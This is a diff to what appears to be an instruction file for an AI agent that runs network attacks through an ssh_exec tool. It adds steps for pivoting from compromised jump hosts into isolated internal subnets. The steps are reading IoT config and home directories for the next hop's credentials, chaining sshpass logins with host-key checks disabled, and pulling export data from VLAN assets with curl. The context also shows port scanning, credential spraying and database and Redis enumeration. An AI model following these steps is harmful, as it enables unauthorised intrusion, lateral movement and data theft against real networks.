@@ -154,6 +154,13 @@ for ip in $(seq 1 50); do (nc -z -w1 192.168.100.$ip 6379 2>/dev/null && echo "1
 ```
 
 Then for each discovered IP, immediately try all credentials from pool.
+For isolated internal subnets not directly reachable from the scanner (no route / timeout on direct try_credential):
+- Check `/etc/iot/*.conf` (especially `/etc/iot/next-hop.conf`) and `/home/*/` on compromised entry/relay hosts to find the next internal hop IP, user, ports, and export paths.
+- Chain through the compromised jump host via `ssh_exec`:
+  `ssh_exec(jump_ip, jump_user, jump_pwd, "sshpass -p '<NEXT_PWD>' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=5 <NEXT_USER>@<NEXT_IP> 'id && cat /etc/iot/*.conf 2>/dev/null'")`
+- Reach HTTP services on isolated VLAN assets via the intermediate relay with `curl -sS`:
+  `ssh_exec(jump_ip, jump_user, jump_pwd, "sshpass -p '<RELAY_PWD>' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null <RELAY_USER>@<RELAY_IP> 'curl -sS http://<ASSET_IP>:8080/export'")`
+- Never invent credentials or claim a pivot succeeded unless the nested command actually returns `uid=` or remote data.
 For DB (3306): ssh_exec(router_ip, u, p, "mysql -h TARGET -uroot --connect-timeout=3 -e 'SHOW DATABASES;' 2>/dev/null")
 For Redis (6379): ssh_exec(router_ip, u, p, "redis-cli -h TARGET --no-auth-warning KEYS '*' 2>/dev/null | head -20")
 
